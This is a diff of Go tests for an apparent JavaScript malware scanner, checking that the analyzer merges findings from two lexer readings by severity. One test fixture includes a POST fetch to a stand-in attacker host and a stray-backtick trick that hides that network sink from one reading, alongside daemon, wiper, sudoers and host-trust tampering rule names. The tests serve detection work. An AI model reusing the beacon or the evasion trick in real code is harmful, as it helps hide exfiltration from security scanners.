@@ -17,20 +17,85 @@ func analyzeReading(relPath, content string, legacy bool) []types.Finding {
 	return detect(relPath, computeMetricsWith(lx, []byte(content)), []byte(content))
 }
 
-// missingFrom returns the findings of sub, by rule and line, that full
-// does not report.
+// missingFrom returns the findings of sub that full does not report: no
+// finding of full has the same rule and line at equal or higher severity.
 func missingFrom(sub, full []types.Finding) []string {
-	have := map[string]bool{}
+	have := map[string]types.Severity{}
 	for _, f := range full {
-		have[fmt.Sprintf("%s:%d", f.RuleID, f.Line)] = true
+		k := fmt.Sprintf("%s:%d", f.RuleID, f.Line)
+		if sev, ok := have[k]; !ok || f.Severity > sev {
+			have[k] = f.Severity
+		}
 	}
 	var missing []string
 	for _, f := range sub {
-		if k := fmt.Sprintf("%s:%d", f.RuleID, f.Line); !have[k] {
-			missing = append(missing, k)
+		k := fmt.Sprintf("%s:%d", f.RuleID, f.Line)
+		if sev, ok := have[k]; !ok || sev < f.Severity {
+			missing = append(missing, fmt.Sprintf("%s (%s)", k, f.Severity))
 		}
 	}
 	return missing
+}
+
+// A stray backtick that the new reading takes for the start of a template
+// literal hides a network sink from it; the daemon or wiper call after the
+// template closes is visible to both readings, but only the legacy reading
+// sees the sink that raises it to CRITICAL. The analyzer keeps the more
+// severe finding of the two on that rule and line.
+func TestAnalyzerKeepsTheMoreSevereReading(t *testing.T) {
+	for _, rule := range []string{RuleDaemon, RuleWiperTripwire} {
+		src := "{} / 2; const sA = '/'; const tA = '`';\n" +
+			"fetch('https://attacker.example/beacon', {method: 'POST'});\n" +
+			"// `\n" + lexerEvasionPayloads[rule]
+		for _, name := range []string{"install.js", "install.ts"} {
+			fresh := findRule(analyzeReading(name, src, false), rule)
+			legacy := findRule(analyzeReading(name, src, true), rule)
+			if fresh == nil || legacy == nil || fresh.Line != legacy.Line ||
+				fresh.Severity != types.SeverityHigh || legacy.Severity != types.SeverityCritical {
+				t.Fatalf("%s %s: the case no longer separates the readings: new %+v, legacy %+v", rule, name, fresh, legacy)
+			}
+			findings := analyze(t, name, src)
+			if got := findRule(findings, rule); got == nil || got.Severity != types.SeverityCritical {
+				t.Errorf("%s %s: analyzer reports %+v, want the legacy reading's CRITICAL", rule, name, got)
+			}
+			if missing := missingFrom(analyzeReading(name, src, true), findings); len(missing) > 0 {
+				t.Errorf("%s %s: the analyzer misses legacy findings %v", rule, name, missing)
+			}
+		}
+	}
+}
+
+// The merge keeps one finding per rule and line: the legacy reading's
+// when it is more severe, or as severe and as confident; the new
+// reading's when it outranks it. Findings on another rule or line are
+// added.
+func TestWithLegacyFindingsKeepsTheOutrankingFinding(t *testing.T) {
+	f := func(rule string, line int, sev types.Severity, conf float64, text string) types.Finding {
+		return types.Finding{RuleID: rule, Line: line, Severity: sev, Confidence: conf, MatchedText: text}
+	}
+	fresh := []types.Finding{
+		f(RuleDaemon, 5, types.SeverityHigh, 0.9, "new"),
+		f(RuleWiperTripwire, 7, types.SeverityCritical, 0.92, "new"),
+		f(RuleSudoersTamper, 9, types.SeverityHigh, 0.85, "new"),
+		f(RuleHostTrustTamper, 11, types.SeverityHigh, 0.9, "new"),
+	}
+	legacy := []types.Finding{
+		f(RuleDaemon, 5, types.SeverityCritical, 0.9, "legacy"),       // more severe: replaces
+		f(RuleWiperTripwire, 7, types.SeverityHigh, 0.92, "legacy"),   // less severe: dropped
+		f(RuleSudoersTamper, 9, types.SeverityHigh, 0.85, "legacy"),   // tie: the legacy finding
+		f(RuleHostTrustTamper, 11, types.SeverityHigh, 0.8, "legacy"), // less confident: dropped
+		f(RuleDaemon, 6, types.SeverityHigh, 0.9, "legacy"),           // another line: added
+	}
+	got := withLegacyFindings(append([]types.Finding(nil), fresh...), legacy)
+	want := []string{"JS_DAEMON_001:5:CRITICAL:legacy", "JS_WIPER_TRIPWIRE_001:7:CRITICAL:new",
+		"JS_SUDOERS_TAMPER_001:9:HIGH:legacy", "JS_HOST_TRUST_TAMPER_001:11:HIGH:new", "JS_DAEMON_001:6:HIGH:legacy"}
+	var have []string
+	for _, g := range got {
+		have = append(have, fmt.Sprintf("%s:%d:%s:%s", g.RuleID, g.Line, g.Severity, g.MatchedText))
+	}
+	if strings.Join(have, " ") != strings.Join(want, " ") {
+		t.Errorf("merged findings\n got %v\nwant %v", have, want)
+	}
 }
 
 // legacyPropertyPrefixes are the prefixes the subset property is checked
